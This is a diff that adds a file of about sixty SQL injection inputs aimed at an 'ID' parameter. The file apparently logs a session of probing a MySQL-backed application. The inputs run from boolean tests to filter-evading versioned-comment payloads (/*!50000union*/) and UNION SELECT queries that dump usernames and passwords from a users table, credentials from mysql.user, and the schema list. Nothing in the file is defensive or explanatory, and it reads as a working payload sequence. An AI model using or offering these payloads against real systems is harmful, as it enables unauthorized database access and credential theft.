@@ -1,0 +1,59 @@
+ID:1
+ID:-1 union select 1,version(),3-- 
+ID:1
+ID:1 and 1=1
+ID:1 and 1=2
+ID:-1 union select 1,2,3-- 
+ID:1
+ID:1 AND 1=2
+ID:1
+ID:2
+ID:3
+ID:1/*!50000and*/1=1
+ID:1/*!50000and*/1=2
+ID:1/*!50000and*/1=999
+ID:1/*!50000or*/1=1
+ID:1/*!50000and*/2=2
+ID:-1
+ID:1/*!50000order*//*!50000by*/99
+ID:-1/*!50000union*//*!50000select*/1,2,3
+ID:-1/*!50000union*//*!50000select*/1,2,3#
+ID:-1/*!50000union*//*!50000select*/1,user(),3
+ID:-1/*!50000union*//*!50000select*/1,database(),3
+ID:-1/*!50000union*//*!50000select*/1,version(),3
+ID:-1/*!50000union*//*!50000select*/1,current_user(),3
+ID:-1/*!50000union*//*!50000select*/1,count(*),3 from users
+ID:-1/*!50000union*//*!50000select*/1,group_concat(username,0x3a,password),3 from users
+ID:1/*!50000and*/1=1
+ID:1/*!50000and*/1=2
+ID:-1/*!50000union*//*!50000select*/1,database(),3
+ID:-1/*!50000union*//*!50000select*/1,group_concat(username,0x3a,password),3 from users
+ID:1
+ID:1
+ID:1||1
+ID:1||1=1
+ID:1||1=2
+ID:1&&1=1
+ID:1 regexp 1
+ID:0||1
+ID:2-1
+ID:1-- -
+ID:1
+ID:0
+ID:0||1
+ID:0||1=1
+ID:1&&1=1
+ID:2-1
+ID:1
+ID:0
+ID:0||1
+ID:0||2
+ID:1
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,2,3
+ID:0x31
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,database(),version()
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,user(),current_user()
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,group_concat(username,0x3a,password),3 FROM users
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,group_concat(table_name,0x3a,database_name),3 FROM mysql.innodb_table_stats
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,group_concat(concat_ws(0x3a,user,host,password)),3 FROM mysql.user
+ID:-1 /*!50000UNION*/ /*!50000SELECT*/ 1,group_concat(schema_name),3 FROM /*!50000information_schema*/.schemata
